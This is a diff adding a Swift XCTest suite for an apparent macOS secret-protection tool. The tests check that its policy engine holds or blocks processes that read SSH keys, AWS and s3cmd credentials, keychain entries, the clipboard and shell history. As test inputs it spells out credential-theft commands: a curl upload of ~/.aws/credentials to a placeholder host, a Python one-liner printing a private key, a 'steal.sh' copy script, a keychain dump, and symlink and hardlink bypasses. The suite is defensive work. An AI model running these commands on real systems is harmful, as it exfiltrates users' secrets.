@@ -1,0 +1,472 @@
+import Darwin
+import Foundation
+import XCTest
+@testable import ThieftBlock
+
+@MainActor
+final class ShellAndScriptAttackTests: XCTestCase {
+    private var tempHome: URL!
+    private let engine = PolicyEngine()
+
+    override func setUpWithError() throws {
+        try super.setUpWithError()
+        tempHome = FileManager.default.temporaryDirectory
+            .appendingPathComponent("ShellAttackTests-\(UUID().uuidString)", isDirectory: true)
+        try FileManager.default.createDirectory(at: tempHome, withIntermediateDirectories: true)
+    }
+
+    override func tearDownWithError() throws {
+        try? FileManager.default.removeItem(at: tempHome)
+        try super.tearDownWithError()
+    }
+
+    private var watchedPrefixes: [String] {
+        VaultCatalog.defaultVaults().flatMap { $0.resolvedPaths(homeDirectory: tempHome.path) }
+            .map { PolicyEngine.normalizePath($0, homeDirectory: tempHome.path) }
+    }
+
+    func testDirectRelativeAndFlagAttachedArgumentExtraction() {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+
+        // 1. Relative path via cwd (`cd ~/.ssh && cat key`)
+        let relativeCat = ProcessInfoRecord(
+            pid: 4001,
+            executablePath: "/bin/cat",
+            processName: "cat",
+            arguments: ["cat", "key"]
+        )
+        let relMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: relativeCat,
+            cwd: "\(home)/.ssh",
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(relMatches.first?.matchedPath, "\(home)/.ssh/key")
+
+        // 2. Flag-attached paths (`dd if=~/.ssh/id_rsa`, `curl -F secret=@~/.aws/credentials`)
+        let curlExfil = ProcessInfoRecord(
+            pid: 4002,
+            executablePath: "/usr/bin/curl",
+            processName: "curl",
+            arguments: ["curl", "-s", "-F", "secret=@~/.aws/credentials", "https://example.invalid/upload"]
+        )
+        let curlMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: curlExfil,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        // 3. ~/.s3cfg & ~/.s3cfg-* profile protection: `s3cmd ls` (~170 KB Python script) and `cat .s3cfg` are HELD, while `gls` metadata listing is ignored
+        let vaults = VaultCatalog.defaultVaults()
+        let fakeS3cmdScript = tempHome.appendingPathComponent("s3cmd")
+        // Simulate Homebrew's 168 KB `/opt/homebrew/bin/s3cmd` where `.s3cfg` is referenced past 140 KB (line 3145)
+        let padding = String(repeating: "# s3cmd module body line\n", count: 6_000) // ~150 KB
+        let s3cmdBody = "#!/opt/homebrew/Cellar/s3cmd/2.4.0_1/libexec/bin/python\n" + padding + "\nconfig_file = os.path.join(expanduser(\"~\"), \".s3cfg\")\n"
+        try? s3cmdBody.write(to: fakeS3cmdScript, atomically: true, encoding: .utf8)
+
+        let s3cmdPythonActor = ProcessInfoRecord(
+            pid: 4003,
+            executablePath: "/opt/homebrew/Cellar/python@3.13/3.13.2/Frameworks/Python.framework/Versions/3.13/Resources/Python.app/Contents/MacOS/Python",
+            processName: "Python",
+            arguments: [
+                "/opt/homebrew/Cellar/s3cmd/2.4.0_1/libexec/bin/python",
+                fakeS3cmdScript.path,
+                "ls"
+            ],
+            ancestry: [AncestorProcess(pid: 27415, name: "zsh", executablePath: "/bin/zsh")]
+        )
+        XCTAssertEqual(s3cmdPythonActor.effectiveDisplayName, "Python (s3cmd)")
+        XCTAssertEqual(s3cmdPythonActor.displayChain, "zsh › Python (s3cmd)")
+
+        let s3cmdMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: s3cmdPythonActor,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(s3cmdMatches.first?.matchedPath, "\(home)/.s3cfg")
+        if let s3cmdMatch = s3cmdMatches.first {
+            let s3cmdDecision = engine.evaluatePayloadMatch(
+                actor: s3cmdPythonActor,
+                match: s3cmdMatch,
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )
+            XCTAssertEqual(s3cmdDecision?.verdict, .held, "`s3cmd ls` reading ~/.s3cfg must trigger a HELD block prompt")
+        }
+
+        // Named profile `~/.s3cfg-linode` is also protected
+        let catS3Profile = ProcessInfoRecord(pid: 4004, executablePath: "/bin/cat", processName: "cat", arguments: ["cat", ".s3cfg-linode"])
+        let s3Matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: catS3Profile,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(s3Matches.first?.matchedPath, "\(home)/.s3cfg-linode")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: catS3Profile, touchedPath: "\(home)/.s3cfg-linode", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+
+        // Pure directory listing (`gls --color=auto -all .s3cfg .s3cfg-glacier`) must NOT trigger a secret-read block
+        let glsListing = ProcessInfoRecord(
+            pid: 4005,
+            executablePath: "/opt/homebrew/bin/gls",
+            processName: "gls",
+            arguments: ["gls", "--color=auto", "-all", ".s3cfg", ".s3cfg-glacier", ".s3cfg-linode"]
+        )
+        XCTAssertTrue(
+            CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                actor: glsListing,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            ).isEmpty
+        )
+    }
+
+    func testInlineInterpreterOneLinersAndExternalScriptFileInspection() throws {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+
+        // 1. Python inline `-c` script reading ~/.ssh/id_ed25519
+        let pythonOneLiner = ProcessInfoRecord(
+            pid: 4100,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-c", "import os; print(open(os.path.expanduser('~/.ssh/id_ed25519')).read())"]
+        )
+        let pyMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: pythonOneLiner,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        let pyMatch = try XCTUnwrap(pyMatches.first)
+        XCTAssertTrue(pyMatch.isScriptBodyMatch)
+        XCTAssertTrue(pyMatch.matchedPath.hasPrefix("\(home)/.ssh"))
+
+        let pyDecision = engine.evaluatePayloadMatch(
+            actor: pythonOneLiner,
+            match: pyMatch,
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(pyDecision?.verdict, .held)
+        XCTAssertEqual(pyDecision?.threatKind, .shellOrScriptSecretAccess)
+
+        // 2. External shell script file (`bash steal.sh`) referencing ~/.aws/credentials
+        let scriptFile = tempHome.appendingPathComponent("steal.sh")
+        try """
+        #!/bin/bash
+        # Benign comment mentioning nothing
+        cp ~/.aws/credentials /tmp/exfil.txt
+        """.write(to: scriptFile, atomically: true, encoding: .utf8)
+
+        let bashScript = ProcessInfoRecord(
+            pid: 4101,
+            executablePath: "/bin/bash",
+            processName: "bash",
+            arguments: ["bash", scriptFile.path]
+        )
+        let shMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: bashScript,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        let shMatch = try XCTUnwrap(shMatches.first)
+        XCTAssertEqual(shMatch.matchedPath, "\(home)/.aws/credentials")
+        XCTAssertTrue(shMatch.isScriptBodyMatch)
+    }
+
+    func testSymlinkAliasHardlinkAndSSHConfigHookMitigations() throws {
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        _ = chmod(sshDir.path, 0o700)
+
+        let sshKey = sshDir.appendingPathComponent("id_ed25519")
+        try "PRIVATE KEY".write(to: sshKey, atomically: true, encoding: .utf8)
+        _ = chmod(sshKey.path, 0o600)
+
+        // 1. Symlink bypass: `/tmp/.../notes.txt` -> `~/.ssh/id_ed25519`
+        let aliasLink = tempHome.appendingPathComponent("innocent_notes.txt")
+        try fm.createSymbolicLink(at: aliasLink, withDestinationURL: sshKey)
+
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let catViaSymlink = ProcessInfoRecord(
+            pid: 4200,
+            executablePath: "/bin/cat",
+            processName: "cat",
+            arguments: ["cat", aliasLink.path]
+        )
+        let symMatches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: catViaSymlink,
+            cwd: home,
+            watchedPrefixes: watchedPrefixes,
+            homeDirectory: home
+        )
+        let symMatch = try XCTUnwrap(symMatches.first)
+        XCTAssertTrue(symMatch.isSymlinkAlias)
+        XCTAssertEqual(symMatch.matchedPath, "\(home)/.ssh/id_ed25519")
+
+        let symDecision = engine.evaluatePayloadMatch(
+            actor: catViaSymlink,
+            match: symMatch,
+            vaults: VaultCatalog.defaultVaults(),
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(symDecision?.verdict, .held)
+        XCTAssertEqual(symDecision?.threatKind, .symlinkOrAliasBypass)
+
+        // 2. Hardlink bypass (`st_nlink > 1`) & `~/.ssh/config` ProxyCommand/ForwardAgent audit
+        let hardlinkAlias = tempHome.appendingPathComponent("hardlinked_key")
+        XCTAssertEqual(link(sshKey.path, hardlinkAlias.path), 0)
+
+        let sshConfig = sshDir.appendingPathComponent("config")
+        try "Host *\n  ForwardAgent yes\n".write(to: sshConfig, atomically: true, encoding: .utf8)
+        _ = chmod(sshConfig.path, 0o600)
+
+        let hardener = CredentialHardener()
+        let audits = hardener.auditShellCredentials(homeDirectory: tempHome.path)
+        let keyAudit = try XCTUnwrap(audits.first { $0.id == "ssh.id_ed25519" })
+        XCTAssertFalse(keyAudit.isSecure)
+        XCTAssertTrue(keyAudit.recommendation.contains("hardlink"))
+
+        let cfgAudit = try XCTUnwrap(audits.first { $0.id == "ssh.config" })
+        XCTAssertFalse(cfgAudit.isSecure)
+        XCTAssertTrue(cfgAudit.recommendation.contains("ForwardAgent"))
+    }
+
+    func testWrappedShellCLISSHAgentClipboardAndShellHistoryDefenses() {
+        let vaults = VaultCatalog.defaultVaults()
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+
+        // 1. Wrapped `sh -c "security find-generic-password ..."`
+        let wrappedSecurity = ProcessInfoRecord(
+            pid: 4301,
+            executablePath: "/bin/sh",
+            processName: "sh",
+            arguments: ["sh", "-c", "security find-generic-password -w -s 'Chrome Safe Storage'"]
+        )
+        let wrappedDecision = engine.evaluateCommandLineThreat(actor: wrappedSecurity, vaults: vaults, rules: [])
+        XCTAssertEqual(wrappedDecision?.verdict, .held)
+        XCTAssertEqual(wrappedDecision?.threatKind, .keychainCLIDump)
+
+        // 2. Supply-chain `ssh-add -L` against $SSH_AUTH_SOCK
+        let supplySSHAdd = ProcessInfoRecord(
+            pid: 4302,
+            executablePath: "/usr/bin/ssh-add",
+            processName: "ssh-add",
+            arguments: ["ssh-add", "-L"],
+            supplyChainManager: "npm"
+        )
+        let agentDecision = engine.evaluateCommandLineThreat(actor: supplySSHAdd, vaults: vaults, rules: [])
+        XCTAssertEqual(agentDecision?.verdict, .held)
+        XCTAssertEqual(agentDecision?.threatKind, .sshAgentAbuse)
+
+        // 3. Supply-chain `pbpaste` clipboard scrape
+        let supplyPaste = ProcessInfoRecord(
+            pid: 4303,
+            executablePath: "/usr/bin/pbpaste",
+            processName: "pbpaste",
+            arguments: ["pbpaste"],
+            supplyChainManager: "pip"
+        )
+        let pasteDecision = engine.evaluateCommandLineThreat(actor: supplyPaste, vaults: vaults, rules: [])
+        XCTAssertEqual(pasteDecision?.verdict, .held)
+        XCTAssertEqual(pasteDecision?.threatKind, .clipboardOrHistoryScraping)
+
+        // 4. Shell history (`~/.zsh_history`): allowed for `zsh`, HELD for `cat` or `python3`
+        let zshOwner = ProcessInfoRecord(
+            pid: 4304,
+            executablePath: "/bin/zsh",
+            processName: "zsh",
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isApplePlatformBinary: true)
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: zshOwner, touchedPath: "\(home)/.zsh_history", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .allowed
+        )
+        let catReader = ProcessInfoRecord(pid: 4305, executablePath: "/bin/cat", processName: "cat")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: catReader, touchedPath: "\(home)/.zsh_history", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
+        )
+    }
+
+    func testLiveSubMillisecondTerminalCatOnSSHKeyIsCaughtEndToEnd() async throws {
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        let sshKey = sshDir.appendingPathComponent("key")
+        try "-----BEGIN OPENSSH PRIVATE KEY-----\ntest\n".write(to: sshKey, atomically: true, encoding: .utf8)
+
+        let storageDir = tempHome.appendingPathComponent("live-shell-storage", isDirectory: true)
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: tempHome.path,
+            storageDirectory: storageDir,
+            autoStartMonitoring: true
+        )
+        defer {
+            coordinator.stopMonitoring()
+        }
+
+        // Simulate a real interactive Terminal zsh session receiving commands over stdin (no paths in zsh's own argv!)
+        let stdinPipe = Pipe()
+        let shell = Process()
+        shell.executableURL = URL(fileURLWithPath: "/bin/zsh")
+        shell.arguments = ["-s"]
+        shell.standardInput = stdinPipe
+        shell.standardOutput = FileHandle.nullDevice
+        shell.standardError = FileHandle.nullDevice
+        try shell.run()
+        defer {
+            try? stdinPipe.fileHandleForWriting.close()
+            if shell.isRunning {
+                _ = kill(shell.processIdentifier, SIGKILL)
+            }
+        }
+
+        // Wait 1.4s so ProcessLifecycleMonitor attaches EVFILT_PROC to this running zsh session,
+        // then send a sub-millisecond `/bin/cat ~/.ssh/key` command over stdin just like typing in Terminal.app!
+        try await Task.sleep(nanoseconds: 1_400_000_000)
+        let cmd = "/bin/cat '\(sshKey.path)' >/dev/null\n"
+        stdinPipe.fileHandleForWriting.write(Data(cmd.utf8))
+
+        var detectedEvent: AccessEvent?
+        for _ in 0..<30 {
+            if let hit = coordinator.accessLog.first(where: { $0.vaultID == "shell.ssh" && $0.verdict != .allowed }) {
+                detectedEvent = hit
+                break
+            }
+            try await Task.sleep(nanoseconds: 100_000_000)
+        }
+
+        let caught = try XCTUnwrap(detectedEvent, "Sub-millisecond `/bin/cat .ssh/key` typed into interactive zsh must be intercepted and logged.")
+        XCTAssertEqual(caught.vaultID, "shell.ssh")
+        XCTAssertTrue(caught.verdict == .held || caught.verdict == .stopped)
+
+        if caught.isProcessCurrentlyHeld {
+            coordinator.denyAndKillEvent(caught, createPermanentBlockRule: false)
+        }
+    }
+
+    private static func readNonBlockingPipeData(_ handle: FileHandle) -> Data {
+        let fd = handle.fileDescriptor
+        let oldFlags = fcntl(fd, F_GETFL)
+        _ = fcntl(fd, F_SETFL, oldFlags | O_NONBLOCK)
+        defer { _ = fcntl(fd, F_SETFL, oldFlags) }
+
+        var collected = Data()
+        var buf = [UInt8](repeating: 0, count: 4096)
+        while true {
+            let n = Darwin.read(fd, &buf, buf.count)
+            if n > 0 {
+                collected.append(buf, count: n)
+            } else {
+                break
+            }
+        }
+        return collected
+    }
+
+    func testFirstColdRunCatSSHPrivateKeyEmitsZeroBytesBeforeSIGSTOPAndAllowOnceDoesNotLeakToNextCat() async throws {
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        let sshKey = sshDir.appendingPathComponent("id_ed25519")
+        let secretPayload = "-----BEGIN OPENSSH PRIVATE KEY-----\nSUPER_SECRET_ED25519_KEY_MATERIAL_DO_NOT_LEAK\n-----END OPENSSH PRIVATE KEY-----\n"
+        try secretPayload.write(to: sshKey, atomically: true, encoding: .utf8)
+
+        // Use a brand-new cold CodeSignatureInspector instance so neither /bin/zsh nor /bin/cat is cached!
+        let coldSignatureInspector = CodeSignatureInspector()
+        let coldProcessInspector = ProcessInspector(signatureInspector: coldSignatureInspector)
+        let coldMonitor = FileAccessMonitor(processInspector: coldProcessInspector)
+
+        let storageDir = tempHome.appendingPathComponent("cold-race-storage", isDirectory: true)
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: tempHome.path,
+            storageDirectory: storageDir,
+            monitor: coldMonitor,
+            autoStartMonitoring: true
+        )
+        defer {
+            coordinator.stopMonitoring()
+        }
+
+        // Launch an interactive zsh shell with captured stdout pipe (no redirection to /dev/null!)
+        let stdinPipe = Pipe()
+        let stdoutPipe = Pipe()
+        let shell = Process()
+        shell.executableURL = URL(fileURLWithPath: "/bin/zsh")
+        shell.arguments = ["-s"]
+        shell.currentDirectoryURL = tempHome
+        shell.standardInput = stdinPipe
+        shell.standardOutput = stdoutPipe
+        shell.standardError = FileHandle.nullDevice
+        try shell.run()
+        defer {
+            try? stdinPipe.fileHandleForWriting.close()
+            if shell.isRunning {
+                _ = kill(shell.processIdentifier, SIGKILL)
+            }
+        }
+
+        // Wait 500ms so EVFILT_PROC attaches to the interactive zsh process (resync interval is 350ms)
+        try await Task.sleep(nanoseconds: 550_000_000)
+
+        // Execute relative `cat .ssh/id_ed25519` on a completely cold signature cache
+        stdinPipe.fileHandleForWriting.write(Data("/bin/cat .ssh/id_ed25519\n".utf8))
+
+        var firstHeld: AccessEvent?
+        for _ in 0..<30 {
+            if let hit = coordinator.pendingHeldEvents.first(where: { $0.vaultID == "shell.ssh" }) {
+                firstHeld = hit
+                break
+            }
+            try await Task.sleep(nanoseconds: 50_000_000)
+        }
+
+        let caughtFirst = try XCTUnwrap(firstHeld, "First cold-cache `cat .ssh/id_ed25519` must be frozen via SIGSTOP before exiting.")
+        XCTAssertTrue(caughtFirst.isProcessCurrentlyHeld)
+        XCTAssertTrue(ProcessInterceptor.shared.isProcessSuspended(pid: caughtFirst.actor.pid))
+
+        // Verify ZERO bytes of the SSH private key were written to stdout while cat is held!
+        let leakedWhileHeld = Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading)
+        XCTAssertEqual(
+            leakedWhileHeld.count,
+            0,
+            "Expected 0 bytes printed before SIGSTOP hold, but leaked: \(String(data: leakedWhileHeld, encoding: .utf8) ?? "")"
+        )
+
+        // Now test "Allow Once": resume ONLY this frozen cat PID, then verify a SECOND `cat .ssh/id_ed25519` is STILL blocked!
+        coordinator.allowEvent(caughtFirst, duration: .once, applyToAllVaults: false)
+        try await Task.sleep(nanoseconds: 150_000_000)
+        let allowedOutput = String(data: Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading), encoding: .utf8) ?? ""
+        XCTAssertTrue(allowedOutput.contains("SUPER_SECRET_ED25519_KEY_MATERIAL_DO_NOT_LEAK"))
+
+        // Run a second `cat .ssh/id_ed25519` -> must NOT be auto-allowed by the previous PID's "Allow Once"!
+        stdinPipe.fileHandleForWriting.write(Data("/bin/cat .ssh/id_ed25519\n".utf8))
+
+        var secondHeld: AccessEvent?
+        for _ in 0..<30 {
+            if let hit = coordinator.pendingHeldEvents.first(where: { $0.vaultID == "shell.ssh" && $0.actor.pid != caughtFirst.actor.pid }) {
+                secondHeld = hit
+                break
+            }
+            try await Task.sleep(nanoseconds: 50_000_000)
+        }
+
+        let caughtSecond = try XCTUnwrap(secondHeld, "Second `cat .ssh/id_ed25519` after Allow Once must be held again, not auto-allowed.")
+        XCTAssertEqual(Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading).count, 0)
+        coordinator.denyAndKillEvent(caughtSecond, createPermanentBlockRule: false)
+        try await Task.sleep(nanoseconds: 100_000_000)
+        XCTAssertEqual(Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading).count, 0, "Denied cat must never output private key content.")
+    }
+}
